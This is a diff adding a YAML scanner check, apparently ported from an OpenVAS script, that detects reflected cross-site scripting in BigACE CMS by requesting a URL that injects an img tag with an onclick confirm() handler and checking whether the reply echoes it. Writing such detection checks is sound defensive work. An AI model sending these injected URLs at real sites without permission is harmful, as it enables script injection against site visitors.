@@ -1,0 +1,90 @@
+# BigACE CMS — cross-site scripting through the requested URL
+#
+# BIGACE writes the requested path into its reply without neutralising an injected onclick attribute, so an
+# image tag placed in the URL is returned with a working event handler.
+#
+# Detection (QoD 70, read-only): under /, /bigace and /cms, GET / must answer with a page holding
+# 'content="BIGACE'; then GET /%22%3E%3Cimg%20src=d%20onclick=confirm(<random token>);%3E (request line sent
+# verbatim) must answer with a body holding "`` &lt;img src=d onclick=confirm(TOKEN) ``" (the NASL's pattern).
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_bigace_cms_xss_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: the confirm argument is a random token instead of document.cookie, so a stale or cached page cannot match.
+uid: 9b0436b1-b3ae-4616-8797-3891ada55584
+name: "BigACE CMS requested URL cross-site scripting"
+description: |
+  BIGACE echoes the requested URL in its reply without neutralising an injected onclick attribute, which
+  allows cross-site scripting.
+
+  This check first confirms that the site is BIGACE (the generator marker of its home page), then requests a
+  path holding a quote, an img tag and an onclick handler with a random token, and reports the issue when the
+  reply reflects the handler. Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [bigace, xss]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2015/gb_bigace_cms_xss_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ tok: "noctis" + rand_hex(6) }
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/bigace", "/cms"]
+
+  - id: init-xss
+    action: set_var
+    var_name: xss
+    var_value: {connected: false, banner: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    path: "{{dir}}/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate
+
+  - id: inject
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/%22%3E%3Cimg%20src=d%20onclick=confirm({{sc.tok}});%3E HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "gate.status >= 200 && gate.status < 400 && stridx(gate.body, \"content=\\\"BIGACE\") >= 0"
+    timeout_secs: 10
+    store_as: xss
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let b = if xss.connected && type_of(xss.banner) == "string" { xss.banner } else { "" };
+      let needle = "`` &lt;img src=d onclick=confirm(" + sc.tok + ") ``";
+      #{ ok: stridx(b, needle) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "BigACE CMS requested URL cross-site scripting"
+        description: "BIGACE reflected an img tag with an onclick handler given in the requested URL."
+        remediation: "Update BIGACE to a release that encodes the requested URL in its pages."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "GET {{dir}}/ followed by a quote, an img tag and an onclick handler with a random token returned the handler in the reply"
+      stop: true
